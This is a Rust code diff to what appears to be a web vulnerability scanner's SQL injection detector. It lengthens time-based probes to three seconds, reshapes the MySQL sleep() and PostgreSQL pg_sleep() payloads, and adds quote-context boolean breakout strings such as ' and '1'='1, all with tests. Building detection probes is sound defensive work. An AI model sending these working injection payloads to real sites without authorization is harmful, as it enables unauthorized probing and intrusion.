@@ -57,16 +57,22 @@ pub const PROBES_PER_ROUND: usize = 6;
 pub const DEFAULT_MAX_SQL_DIFF_CHECKS: usize = 2;
 pub const DEFAULT_MAX_SQL_TIMING_CHECKS: usize = 2;
 
-/// Evaluation delay requested by delay probes (milliseconds). Kept under the native
-/// transport's 350 ms per-request budget so a delayed response can still complete; a
-/// backend that exceeds that budget times out and stays unassessed, never confirmed.
-pub const TIMING_DELAY_MS: u64 = 200;
+/// Evaluation delay requested by delay probes (milliseconds). A short delay is swamped by
+/// network and scheduler jitter, so probes request a multi-second delay and rely on the
+/// statistical comparator to separate it from the baseline. This exceeds the historical
+/// 350 ms per-request budget, so it depends on the engine raising the active-probe timeout
+/// cap; a backend that still times out stays unassessed, never confirmed.
+pub const TIMING_DELAY_MS: u64 = 3000;
 /// A delay observation must exceed the baseline median by this margin (milliseconds).
 pub const TIMING_THRESHOLD_MS: u64 = 120;
 /// A no-delay observation must stay within this margin of the baseline median (milliseconds).
 pub const TIMING_JITTER_MS: u64 = 60;
-/// Hard per-candidate wall-clock ceiling across all timing rounds.
-pub const PER_CANDIDATE_TIME_CEILING: Duration = Duration::from_secs(20);
+/// Hard per-candidate wall-clock ceiling across all timing rounds. It must cover
+/// [`MIN_TIMING_ROUNDS`] rounds of two delayed probes each plus network round trips.
+pub const PER_CANDIDATE_TIME_CEILING: Duration = Duration::from_secs(30);
+const _: () = assert!(
+    (MIN_TIMING_ROUNDS as u64) * 2 * TIMING_DELAY_MS < PER_CANDIDATE_TIME_CEILING.as_secs() * 1000
+);
 
 // The comparator below is the statistical seam consumed by the live sampler. It is bounded
 // to at most [`MAX_TIMING_SAMPLES`] observations per class, matching [`MAX_TIMING_ROUNDS`].
@@ -361,6 +367,77 @@ pub fn boolean_payloads(nonce: &str, round: usize) -> (String, String, String, S
     boolean_payloads_for(Dialect::Generic, nonce, round)
 }
 
+/// Syntactic context a boolean breakout assumes for the observed query slot.
+//
+// Staged for the differential engine, which must pass the observed original value before it can
+// call this; it is exercised by the unit tests until that wiring lands.
+#[allow(dead_code)]
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum BooleanContext {
+    /// Numeric or bare value: `<orig> and 1=1`.
+    Numeric,
+    /// Single-quoted string literal: `<orig>' and '1'='1`.
+    SingleQuote,
+    /// Double-quoted string literal: `<orig>" and "1"="1`.
+    DoubleQuote,
+}
+
+#[allow(dead_code)]
+impl BooleanContext {
+    /// Stable, non-sensitive label for evidence text.
+    pub fn label(self) -> &'static str {
+        match self {
+            Self::Numeric => "numeric",
+            Self::SingleQuote => "single_quote",
+            Self::DoubleQuote => "double_quote",
+        }
+    }
+}
+
+/// Context-aware boolean probes that preserve the observed `original` value.
+///
+/// The existing [`boolean_payloads_for`] replaces the whole slot with a reflection marker,
+/// which cannot separate true from false in a numeric or string context. These variants keep
+/// `original` and append a tautology/contradiction so the slot yields a real differential. A
+/// truth-preserving hex marker rides in a trailing string equality so a reflected value still
+/// splits the A/B body hashes without a line comment (`--`) or statement separator (`;`).
+///
+/// The engine does not yet call this; adopting it requires passing the observed original query
+/// value into the differential loop (an engine change tracked separately).
+#[allow(dead_code)]
+pub fn boolean_context_payloads(
+    original: &str,
+    context: BooleanContext,
+    nonce: &str,
+    round: usize,
+) -> (String, String, String, String) {
+    // Each condition is `lhs=rhs`; `lhs` and `rhs` are re-emitted as quoted literals in the
+    // string contexts so the comparison is evaluated inside the broken-out string, not as the
+    // surrounding literal.
+    let make = |kind: &str, lhs: &str, rhs: &str| {
+        let digest =
+            crate::operations::hash(format!("{nonce}|{round}|sqldc|{context:?}|{kind}").as_bytes());
+        let marker = &digest[..PROBE_HEX_LEN];
+        match context {
+            BooleanContext::Numeric => {
+                format!("{original} and {lhs}={rhs} and 'cumo-sqld-{marker}'='cumo-sqld-{marker}'")
+            }
+            BooleanContext::SingleQuote => format!(
+                "{original}' and '{lhs}'='{rhs}' and 'cumo-sqld-{marker}'='cumo-sqld-{marker}"
+            ),
+            BooleanContext::DoubleQuote => format!(
+                "{original}\" and \"{lhs}\"=\"{rhs}\" and \"cumo-sqld-{marker}\"=\"cumo-sqld-{marker}"
+            ),
+        }
+    };
+    (
+        make("ta", "1", "1"),
+        make("fa", "1", "2"),
+        make("tb", "2", "2"),
+        make("fb", "2", "3"),
+    )
+}
+
 /// Timing-class probes for a dialect. Two delay variants request a bounded evaluation delay;
 /// two no-delay counterparts are plain tautologies with independent markers. Delay shapes stay
 /// non-stacked and never issue DDL/DML. Timing alone is never proof of injection.
@@ -381,15 +458,24 @@ pub fn timing_payloads_for(
     let delay_seconds = format!("{:.1}", TIMING_DELAY_MS as f64 / 1000.0);
     match dialect {
         Dialect::Mysql => Ok((
-            make("da", format!(" and sleep({delay_seconds})")),
+            make("da", format!(" and sleep({delay_seconds})=0")),
             make("na", " and 1=1".into()),
-            make("db", format!(" and (select sleep({delay_seconds}))")),
+            make("db", format!(" and (select sleep({delay_seconds}))=0")),
             make("nb", " and 2=2".into()),
         )),
+        // `pg_sleep` returns `void`, so `and pg_sleep(n)` is a type error that the backend
+        // rejects before it sleeps. Wrapping it in a scalar subquery that yields a boolean
+        // keeps the delay in expression position without a statement separator.
         Dialect::Postgresql => Ok((
-            make("da", format!(" and pg_sleep({delay_seconds})")),
+            make(
+                "da",
+                format!(" and (select 1 from pg_sleep({delay_seconds})) is not null"),
+            ),
             make("na", " and 1=1".into()),
-            make("db", format!(" and (select pg_sleep({delay_seconds}))")),
+            make(
+                "db",
+                format!(" and (select 1 from pg_sleep({delay_seconds}) limit 1) is not null"),
+            ),
             make("nb", " and 2=2".into()),
         )),
         Dialect::Mssql | Dialect::Oracle | Dialect::Sqlite | Dialect::H2 | Dialect::Generic => {
@@ -1132,8 +1218,8 @@ mod tests {
         assert_ne!(da, na);
         assert_ne!(da, db);
         assert!(da.starts_with("cumo-sqlt-"));
-        assert!(da.contains("pg_sleep(0.2)"));
-        assert!(db.contains("pg_sleep(0.2)"));
+        assert!(da.contains("pg_sleep(3.0)"));
+        assert!(db.contains("pg_sleep(3.0)"));
         assert!(na.ends_with(" and 1=1"));
         assert!(nb.ends_with(" and 2=2"));
         for payload in [&da, &na, &db, &nb] {
@@ -1225,8 +1311,8 @@ mod tests {
         let mysql = timing_payloads_for(Dialect::Mysql, "nonce", 1)
             .expect("MySQL exposes sleep() in expression position");
         let (delay_a, no_delay_a, delay_b, no_delay_b) = &mysql;
-        assert!(delay_a.contains("sleep(0.2)"));
-        assert!(delay_b.contains("sleep(0.2)"));
+        assert!(delay_a.contains("sleep(3.0)=0"));
+        assert!(delay_b.contains("sleep(3.0))=0"));
         assert!(!delay_a.contains("pg_sleep"));
         assert!(no_delay_a.ends_with(" and 1=1"));
         assert!(no_delay_b.ends_with(" and 2=2"));
@@ -1238,8 +1324,10 @@ mod tests {
         let postgres = timing_payloads_for(Dialect::Postgresql, "nonce", 1)
             .expect("PostgreSQL exposes pg_sleep() in expression position");
         let (delay_a, _, delay_b, _) = &postgres;
-        assert!(delay_a.contains("pg_sleep(0.2)"));
-        assert!(delay_b.contains("(select pg_sleep(0.2))"));
+        // The delay rides in a boolean-valued scalar subquery: `pg_sleep` returns `void`, so a
+        // bare `and pg_sleep(n)` would be a type error rather than a delay.
+        assert!(delay_a.contains("(select 1 from pg_sleep(3.0)) is not null"));
+        assert!(delay_b.contains("(select 1 from pg_sleep(3.0) limit 1) is not null"));
         for payload in [delay_a, delay_b] {
             assert_inert(payload);
             // The MySQL expression form must never leak into the PostgreSQL matrix.
@@ -1265,6 +1353,45 @@ mod tests {
                 .expect("PostgreSQL timing probes are supported"),
             "the legacy wrapper must keep the PostgreSQL matrix"
         );
+    }
+
+    #[test]
+    fn boolean_context_payloads_keep_the_original_value_and_stay_inert() {
+        for context in [
+            BooleanContext::Numeric,
+            BooleanContext::SingleQuote,
+            BooleanContext::DoubleQuote,
+        ] {
+            let payloads = boolean_context_payloads("42", context, "nonce", 1);
+            assert_eq!(payloads, boolean_context_payloads("42", context, "nonce", 1));
+            let (true_a, false_a, true_b, false_b) = &payloads;
+            let mut markers = BTreeSet::new();
+            for payload in [true_a, false_a, true_b, false_b] {
+                assert!(payload.starts_with("42"), "original value kept in {payload:?}");
+                assert_inert(payload);
+                assert!(!payload.to_ascii_lowercase().contains("sleep"));
+                let start = payload.find("cumo-sqld-").expect("reflection marker present")
+                    + "cumo-sqld-".len();
+                markers.insert(payload[start..start + PROBE_HEX_LEN].to_owned());
+            }
+            assert_eq!(markers.len(), 4, "nonce markers must be independent");
+            // A true and a false variant differ only in the injected predicate.
+            assert_ne!(true_a, false_a);
+            assert_ne!(true_b, false_b);
+            assert_ne!(
+                boolean_context_payloads("42", context, "nonce", 2),
+                payloads
+            );
+        }
+        let numeric = boolean_context_payloads("42", BooleanContext::Numeric, "nonce", 1);
+        assert!(numeric.0.contains("42 and 1=1 and "));
+        assert!(numeric.1.contains("42 and 1=2 and "));
+        let single = boolean_context_payloads("42", BooleanContext::SingleQuote, "nonce", 1);
+        assert!(single.0.contains("42' and '1'='1' and "));
+        assert!(single.1.contains("42' and '1'='2' and "));
+        let double = boolean_context_payloads("42", BooleanContext::DoubleQuote, "nonce", 1);
+        assert!(double.0.contains("42\" and \"1\"=\"1\" and "));
+        assert_eq!(BooleanContext::SingleQuote.label(), "single_quote");
     }
 
     #[test]
